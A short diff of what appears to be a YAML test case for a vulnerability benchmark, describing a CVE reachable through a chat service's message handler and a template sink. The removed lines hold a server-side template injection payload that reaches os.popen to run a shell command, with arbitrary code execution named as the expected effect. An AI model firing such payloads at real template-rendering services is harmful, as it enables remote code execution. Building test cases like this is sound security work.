@@ -20,13 +20,6 @@ cve:
     reach_via:
     - chat_service.handle_message
     transitive: true
-  exploit:
-    kind: server_side_template_injection
-    expected_effect: arbitrary_code_execution
-    canonical_payload: '{"message": "{{ cycler.__init__.__globals__.os.popen(''printf
-      VEXDS_HIT > /tmp/vexds_hit_f7_5'').read() }}"}
-
-      '
 synth:
   sink_recipe: |
     from giskard.agents.templates import MessageTemplate
